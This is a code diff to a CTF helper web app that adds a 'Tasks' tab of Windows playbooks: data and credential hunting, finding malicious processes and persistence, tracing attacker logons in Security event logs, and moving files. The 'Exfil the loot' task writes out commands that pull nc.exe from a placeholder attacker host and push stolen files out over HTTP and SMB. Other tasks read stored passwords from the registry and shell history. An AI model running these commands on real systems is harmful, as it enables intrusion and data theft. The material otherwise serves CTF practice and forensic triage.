@@ -155,6 +155,23 @@
   .rm-goto:hover{border-color:var(--accent);color:var(--accent)}
   .rm-goto::before{content:"→ ";color:var(--dim)}
 
+  /* --- Tasks (master-detail) --- */
+  .tk-shell{display:grid;grid-template-columns:minmax(0,1fr);gap:18px}
+  @media(min-width:900px){.tk-shell{grid-template-columns:262px minmax(0,1fr);align-items:start}}
+  .tk-list{display:flex;flex-direction:column;gap:5px}
+  @media(min-width:900px){.tk-list{position:sticky;top:64px}}
+  .tk-item{text-align:left;background:var(--panel2);border:1px solid var(--line);border-left:3px solid transparent;
+    border-radius:9px;padding:9px 13px;cursor:pointer;color:var(--txt);font-family:inherit;font-weight:700;font-size:13.5px;transition:.12s}
+  .tk-item:hover{border-color:var(--accent);color:#fff}
+  .tk-item.on{background:color-mix(in srgb,var(--accent) 16%,var(--panel2));border-left-color:var(--accent);color:#fff}
+  .tk-item small{display:block;font-weight:400;font-size:11px;color:var(--dim);margin-top:2px;font-family:var(--mono);letter-spacing:.2px}
+  .tk-panel{background:linear-gradient(180deg,var(--panel),var(--bg-deep));border:1px solid var(--line);border-radius:16px;overflow:hidden}
+  .tk-phead{padding:16px 17px 14px;border-top:4px solid var(--accent);border-bottom:1px solid var(--line);
+    background:color-mix(in srgb,var(--accent) 12%,var(--panel))}
+  .tk-phead h3{font-family:var(--serif);font-weight:500;margin:0;font-size:21px;line-height:1.14;color:var(--txt)}
+  .tk-phead p{margin:6px 0 0;color:var(--dim);font-size:13px;line-height:1.5}
+  .tk-pbody{padding:6px 17px 18px}
+
   /* --- rendered markdown --- */
   .md{font-size:14.5px}
   .md h1{font-family:var(--serif);font-weight:500;font-size:30px;margin:.2em 0 .5em;padding-bottom:.3em;border-bottom:1px solid var(--line)}
@@ -189,6 +206,7 @@
   <button data-tab="connect">&#127919; Connect</button>
   <button data-tab="solvers">&#129513; Solvers</button>
   <button data-tab="procs">&#128269; Processes</button>
+  <button data-tab="tasks">&#129520; Tasks</button>
   <button data-tab="cheats">&#128209; Cheatsheets</button>
 </nav>
 <main>
@@ -271,6 +289,16 @@
       <div id="procTable"></div>
       <blockquote class="md" style="margin-top:14px"><b>Signature isn't visible in this output.</b> Check it separately on the host:
         <code>Get-AuthenticodeSignature &lt;path.exe&gt; | Select Status,SignerCertificate</code> — a valid Microsoft signature clears most suspicion.</blockquote>
+    </div>
+  </section>
+
+  <section class="tab" id="tasks">
+    <div class="tk-shell">
+      <div class="tk-list" id="tkList"></div>
+      <div class="tk-panel">
+        <div class="tk-phead"><h3 id="tkTitle"></h3><p id="tkNote"></p></div>
+        <div class="tk-pbody" id="tkBody"></div>
+      </div>
     </div>
   </section>
 
@@ -369,7 +397,7 @@ function renderResult(r,body){
       +'<button onclick="copyCmd(this)" data-c="'+esc(r.commands[m])+'">copy</button>'
       +'<button class="'+(rec?"rec":"")+'" onclick=\'openShell("'+m+'")\'>'+(rec?"★ ":"")+'open shell</button></span></div>';}).join("");
   window._shellBody=body;
-  q("#missing").textContent=r.missing_tools.length?"Not installed: "+r.missing_tools.join(", ")+" — the related checks/shells are unavailable until you install it (bash scripts/install-arch.sh).":"";
+  q("#missing").textContent=r.missing_tools.length?"Not installed: "+r.missing_tools.join(", ")+" — the related checks/shells are unavailable until you install the missing tool.":"";
 }
 function copyCmd(b){navigator.clipboard.writeText(b.dataset.c);const t=b.textContent;b.textContent="✓";setTimeout(()=>b.textContent=t,900);}
 async function openShell(method){
@@ -612,6 +640,152 @@ async function loadCheat(name){
 }
 
 // ======================================================================
+// Tasks — master-detail playbooks. Single source for Windows task commands
+// (moved out of jeopardy/07-windows-rdp.md, which now points here).
+// ======================================================================
+const TASKS=[
+ {id:'hunt',name:'Hunt for data',tag:'files · content · registry · history',
+  note:"When you're in a shell (evil-winrm/psexec) or opened PowerShell/cmd in the RDP window.",
+  groups:[
+   {h:'Orient',items:[
+    {c:'whoami ; whoami /priv ; hostname ; ipconfig /all'},
+    {c:'Get-ChildItem C:\\Users',n:'users and their folders'}]},
+   {h:'PowerShell — find files',items:[
+    {c:'Get-ChildItem -Path C:\\ -Recurse -Include *.txt,*.kdbx,*.config,*.xml,*.ini -ErrorAction SilentlyContinue',n:'by name/extension'},
+    {c:"Get-ChildItem -Path C:\\Users -Recurse -EA SilentlyContinue | Where-Object { $_.Name -match 'flag|pass|secret|cred' }",n:'keyword in the name'},
+    {c:"Get-ChildItem -Path C:\\Users -Recurse -File -EA SilentlyContinue | Select-String -Pattern 'flag\\{|password' -List",n:'keyword inside (grep -r)'},
+    {c:'Get-ChildItem C:\\Users -Recurse -File -EA SilentlyContinue | Sort-Object LastWriteTime -Descending | Select FullName,LastWriteTime -First 30',n:'recently modified — often the planted task file'}]},
+   {h:'PowerShell — common stashes',items:[
+    {c:'Get-Content "$env:USERPROFILE\\Desktop\\flag.txt"'},
+    {c:'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon" /v DefaultPassword',n:'autologon password'},
+    {c:'Get-ItemProperty "HKCU:\\Software\\SimonTatham\\PuTTY\\Sessions\\*"',n:'saved PuTTY sessions'},
+    {c:'Get-Content (Get-PSReadlineOption).HistorySavePath',n:'PowerShell history — often holds passwords/commands'}]},
+   {h:'cmd (if PowerShell is unavailable)',items:[
+    {c:'dir /s /b C:\\*.txt',n:'all .txt recursively, paths only'},
+    {c:'where /r C:\\ flag.txt',n:'find a file by name'},
+    {c:'findstr /s /i /m "flag{" C:\\Users\\*.*',n:'files containing "flag{"'}]}]},
+
+ {id:'evil-proc',name:'Find the evil process',tag:'path · parent · cmdline',
+  note:"See not just the name but the path, parent and command line — plain tasklist won't; use WMI/CIM. Paste the CSV into the Processes tab for automatic flagging.",
+  groups:[
+   {h:'Collect for the Processes tab',items:[
+    {c:'Get-CimInstance Win32_Process | Select-Object ProcessId,ParentProcessId,Name,ExecutablePath,CommandLine | ConvertTo-Csv -NoTypeInformation',n:'unambiguous CSV → paste into Processes'}]},
+   {h:'Look by hand',items:[
+    {c:'Get-CimInstance Win32_Process | Select-Object ProcessId,ParentProcessId,Name,ExecutablePath,CommandLine | Format-Table -Auto -Wrap',n:'full picture'},
+    {c:"Get-CimInstance Win32_Process | Where-Object { $_.ExecutablePath -and $_.ExecutablePath -notmatch '\\\\Windows\\\\|\\\\Program Files' } | Select Name,ProcessId,ExecutablePath,CommandLine | Format-Table -Auto -Wrap",n:'not from Windows/Program Files — where evil usually hides'},
+    {c:"Get-Process | ForEach-Object { if ($_.Path) { $s=(Get-AuthenticodeSignature $_.Path).Status; if ($s -ne 'Valid') { '{0,-25} {1}' -f $_.Name,$_.Path } } }",n:'unsigned executables'}]},
+   {h:'Who listens / phones out → which PID',items:[
+    {c:'netstat -ano | findstr LISTENING'},
+    {c:'Get-NetTCPConnection -State Established | Select LocalPort,RemoteAddress,RemotePort,OwningProcess'},
+    {c:'tasklist /fi "pid eq <PID>" /v',n:'map PID → process'}]},
+   {h:'Persistence — where the process comes from',items:[
+    {c:'Get-ItemProperty "HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run","HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"',n:'autostart Run keys'},
+    {c:"Get-CimInstance Win32_Service | Where PathName -match 'Temp|Users|AppData|\\.ps1|cmd' | Select Name,PathName,StartMode",n:'services with a weird binary path'},
+    {c:"Get-ScheduledTask | Where {$_.State -ne 'Disabled'} | Select TaskName,TaskPath",n:'scheduled tasks'}]}]},
+
+ {id:'attacker',name:'Attacker IP + logon time',tag:'Security.evtx — 4624/4688',
+  note:'Main source is the Security log. 4624 = successful logon (account, type, source IP, time, LogonId); 4625 = failed; 4688 = process creation (+ SubjectLogonId); 1102 = log cleared. LogonType: 2=console, 3=network, 10=RDP.',
+  groups:[
+   {h:'All remote logons with source IP',items:[
+    {c:"Get-WinEvent -FilterHashtable @{LogName='Security';Id=4624} | ForEach-Object {\n  $x=[xml]$_.ToXml(); $d=@{}; $x.Event.EventData.Data | % { $d[$_.Name]=$_.'#text' }\n  [pscustomobject]@{ Time=$_.TimeCreated; User=$d['TargetUserName']; Type=$d['LogonType'];\n    IP=$d['IpAddress']; Port=$d['IpPort']; LogonId=$d['TargetLogonId'] }\n} | Where-Object { $_.IP -and $_.IP -notin '-','127.0.0.1','::1' } | Sort-Object Time | Format-Table -Auto",n:"attacker = logon from a foreign IP (often Type 3 or 10); logon time = that 4624's Time"}]},
+   {h:"This attacker's logon (not the latest!)",items:[
+    {c:"... | Where-Object { $_.User -eq 'baduser' } | Sort-Object Time",n:'filter by account'},
+    {c:"... | Where-Object { $_.IP -eq '10.10.3.7' }",n:'filter by IP → Time of the first 4624'}]},
+   {h:'Tie a process/command → IP (who ran commands)',items:[
+    {c:"Get-WinEvent -FilterHashtable @{LogName='Security';Id=4688} | ForEach-Object {\n  $x=[xml]$_.ToXml(); $d=@{}; $x.Event.EventData.Data | % { $d[$_.Name]=$_.'#text' }\n  [pscustomobject]@{Time=$_.TimeCreated;Proc=$d['NewProcessName'];Cmd=$d['CommandLine'];\n    User=$d['SubjectUserName'];LogonId=$d['SubjectLogonId']} }",n:"take the suspicious process's SubjectLogonId → same LogonId in a 4624 → its IpAddress"}]},
+   {h:"If the IP isn't in Security",items:[
+    {c:'Microsoft-Windows-TerminalServices-RemoteConnectionManager/Operational → Event 1149',n:'RDP: user + source IP on connect'},
+    {c:'Microsoft-Windows-PowerShell/Operational → 4104',n:'PowerShell script blocks = the commands themselves'},
+    {c:'C:\\inetpub\\logs\\LogFiles\\W3SVC*\\*.log',n:'web-RCE: attacker IP is in the web-server log, not Security'}]}]},
+
+ {id:'find-file',name:'Find a special file',tag:'name · ext · time · content · ADS',
+  groups:[
+   {h:'By name / extension',items:[
+    {c:'Get-ChildItem C:\\ -Recurse -Filter *.flag -ErrorAction SilentlyContinue'},
+    {c:'Get-ChildItem C:\\ -Recurse -Include *.kdbx,*.ps1,*.bat,*.vbs -EA SilentlyContinue'}]},
+   {h:'Recently created/modified (planted for the task)',items:[
+    {c:'Get-ChildItem C:\\ -Recurse -File -EA SilentlyContinue | Where LastWriteTime -gt (Get-Date).AddDays(-7) | Sort LastWriteTime -Desc | Select FullName,LastWriteTime -First 40'}]},
+   {h:'By content (grep)',items:[
+    {c:"Get-ChildItem C:\\Users -Recurse -File -EA SilentlyContinue | Select-String -Pattern 'flag\\{|CTF\\{' -List | Select Path,Line"}]},
+   {h:'Common stashes + alternate data streams (ADS)',items:[
+    {c:'Get-ChildItem "$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"',n:'autostart'},
+    {c:'Get-ChildItem C:\\Windows\\Temp,$env:TEMP -EA SilentlyContinue',n:'temp'},
+    {c:'Get-Item C:\\path\\to\\file -Stream * | Select Stream,Length',n:'hidden in ADS'}]}]},
+
+ {id:'file-writer',name:'Find a file a process wrote',tag:'timeline · handle · Procmon',
+  note:"Windows doesn't store \"who wrote this file\" in the file. Look two ways: (A) by time/place — where/when it appeared; (B) by process — who holds/wrote it.",
+  groups:[
+   {h:'Where to look',items:[
+    {c:'$env:TEMP ; $env:APPDATA ; $env:LOCALAPPDATA'},
+    {c:'C:\\Windows\\Temp ; C:\\ProgramData ; C:\\Users\\Public',n:'common dumping grounds'},
+    {c:'Get-Item C:\\path\\file -Stream * | Select Stream,Length',n:'alternate data streams'}]},
+   {h:'(A) By time — change timeline',items:[
+    {c:'Get-ChildItem C:\\ -Recurse -File -EA SilentlyContinue | Where LastWriteTime -gt (Get-Date).AddHours(-24) | Sort LastWriteTime -Desc | Select FullName,LastWriteTime,Length -First 50'},
+    {c:'fsutil usn readjournal C: csv | more',n:'NTFS change journal: exact file + time + reason (FileCreate/DataOverwrite/FileDelete); no PID'}]},
+   {h:'(B) By process — who holds/wrote it',items:[
+    {c:'handle64 C:\\path\\file',n:'Sysinternals: who holds the file open now → Process + PID'},
+    {c:'handle64 -p <PID>',n:'reverse: all files this process has open'},
+    {c:'resmon → Disk → "Disk Activity"',n:'File + Image(process)'},
+    {c:'Procmon: Filter → Path contains C:\\path · Operation is WriteFile/CreateFile',n:'the main "who writes to a file" tool; enable capture BEFORE the event'},
+    {c:'Get-WinEvent -LogName Microsoft-Windows-Sysmon/Operational | Where Id -eq 11 | Select TimeCreated,Message -First 20',n:'Sysmon Id 11 = FileCreate (if installed)'}]},
+   {h:'Check the file you found',items:[
+    {c:'Get-Item file | Select CreationTime,LastWriteTime,LastAccessTime',n:'timestomp? (Create later than Write = suspicious)'},
+    {c:'Get-Content file -Stream Zone.Identifier',n:'where it was downloaded from'},
+    {c:'Get-AuthenticodeSignature file | Select Status,SignerCertificate',n:'signature'},
+    {c:'Get-FileHash file -Algorithm SHA256',n:'hash → compare with a known/DB'}]}]},
+
+ {id:'exfil',name:'Exfil the loot',tag:'download · SMB · HTTP',
+  groups:[
+   {h:'From evil-winrm',items:[
+    {c:'download C:\\path\\flag.txt',n:'built-in in the evil-winrm session'}]},
+   {h:'Via SMB',items:[
+    {c:'impacket-smbserver share /tmp -smb2support',n:'on your machine'},
+    {c:'copy C:\\loot\\file \\\\10.10.x.x\\share\\',n:'on the host'}]},
+   {h:'Via HTTP',items:[
+    {c:'python3 -m http.server 80',n:'on your machine'},
+    {c:'powershell -c "Invoke-WebRequest http://10.10.x.x/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe"',n:'pull a tool to the host'},
+    {c:'powershell -c "Invoke-RestMethod -Uri http://10.10.x.x/up -Method Put -InFile C:\\loot\\flag.txt"',n:'push loot out'}]}]},
+];
+
+(function(){
+  const list=q('#tkList'); if(!list) return;
+  function renderBody(groups){
+    const body=q('#tkBody'); body.innerHTML='';
+    if(!groups||!groups.length){body.innerHTML='<p class="muted">No commands for this task.</p>';return;}
+    groups.forEach(g=>{
+      const gd=document.createElement('div');gd.className='rm-grp';
+      const h=document.createElement('h4');const dot=document.createElement('span');dot.className='rm-dot';
+      h.appendChild(dot);h.appendChild(document.createTextNode(g.h));gd.appendChild(h);
+      g.items.forEach(it=>{
+        const c=document.createElement('div');c.className='rm-cmd';
+        const pre=document.createElement('pre');pre.textContent=it.c;c.appendChild(pre);
+        const cp=document.createElement('button');cp.className='rm-cp';cp.type='button';cp.textContent='⧉';
+        cp.addEventListener('click',()=>{if(navigator.clipboard)navigator.clipboard.writeText(it.c);cp.textContent='✓';setTimeout(()=>cp.textContent='⧉',1000);});
+        c.appendChild(cp);
+        if(it.n){const nn=document.createElement('span');nn.className='rm-note';nn.textContent=it.n;c.appendChild(nn);}
+        gd.appendChild(c);
+      });
+      body.appendChild(gd);
+    });
+  }
+  window.tkSelect=function(id){
+    const t=TASKS.find(x=>x.id===id); if(!t) return;
+    document.querySelectorAll('.tk-item').forEach(x=>x.classList.toggle('on',x.dataset.id===id));
+    q('#tkTitle').textContent=t.name;
+    const note=q('#tkNote'); note.textContent=t.note||''; note.style.display=t.note?'block':'none';
+    renderBody(t.groups);
+  };
+  TASKS.forEach(t=>{
+    const b=document.createElement('button');b.className='tk-item';b.dataset.id=t.id;b.type='button';
+    b.appendChild(document.createTextNode(t.name));
+    if(t.tag){const s=document.createElement('small');s.textContent=t.tag;b.appendChild(s);}
+    b.addEventListener('click',()=>window.tkSelect(t.id));
+    list.appendChild(b);
+  });
+  window.tkSelect(TASKS[0].id);
+})();
+
+// ======================================================================
 // Start roadmap — three entry points (graph engine ported from koth_map).
 // Nodes = navigator: 1-3 signpost commands + jump to a tool/reference (SSOT).
 // ======================================================================
@@ -658,7 +832,7 @@ const RN={
   go:{tab:'connect'},next:['ssh_enum']},
 
  rdp_shell_ok:{tier:2,cat:'ok',kick:'RDP · success',title:'✅ Shell works',tag:'WinRM/SSH',sub:'work in a terminal',
-  desc:'You have a WinRM/SSH shell → no GUI needed. It\'s a normal terminal on Arch, so copy-paste works natively both ways — the clipboard problem disappears. Now hunt for data and processes with commands.',
+  desc:'You have a WinRM/SSH shell → no GUI needed. It runs in your local terminal, so copy-paste works natively both ways — the clipboard problem disappears. Now hunt for data and processes with commands.',
   groups:[{h:'Your shell',items:[
     {c:'evil-winrm -i HOST -u user -p pass',n:'inside: upload file ; download file'},
     {c:'native copy-paste',n:'that\'s why a shell beats RDP for "find and submit the flag"'}]}],
@@ -667,13 +841,13 @@ const RN={
   desc:'Only the RDP GUI is left (single session). The main pain is copying text TO the host and back. Do these in order to get the clipboard working both ways; if not — use side channels to move files.',
   groups:[
    {h:'1 · Enable clipboard in the client',items:[
-    {c:'xfreerdp3 /v:HOST /u:user /p:pass /cert:ignore +clipboard',n:'+clipboard = shared clipboard'},
+    {c:'xfreerdp /v:HOST /u:user /p:pass /cert:ignore +clipboard',n:'+clipboard = shared clipboard'},
     {c:'Remmina → connection settings → "Share clipboard"',n:'if using Remmina'}]},
    {h:'2 · Restart rdpclip on the host (most common cause)',items:[
     {c:'taskkill /im rdpclip.exe /f',n:'in the host session (cmd/PowerShell)'},
     {c:'rdpclip.exe',n:'run it again → copy-paste revives both ways, no reconnect'}]},
    {h:'3 · If the clipboard is still dead — workaround',items:[
-    {c:'xfreerdp3 ... /drive:share,/tmp/share',n:'shared drive on the host: move files both ways'},
+    {c:'xfreerdp ... /drive:share,/tmp/share',n:'shared drive on the host: move files both ways'},
     {c:'local: impacket-smbserver pub /tmp/share -smb2support',n:'on host: copy \\\\YOUR_IP\\pub\\file C:\\Temp\\'},
     {c:'local: python3 -m http.server 80',n:'on host: iwr http://YOUR_IP/file -OutFile C:\\Temp\\file'}]}],
   go:{cheat:'jeopardy/07-windows-rdp.md'},next:['rdp_data']},
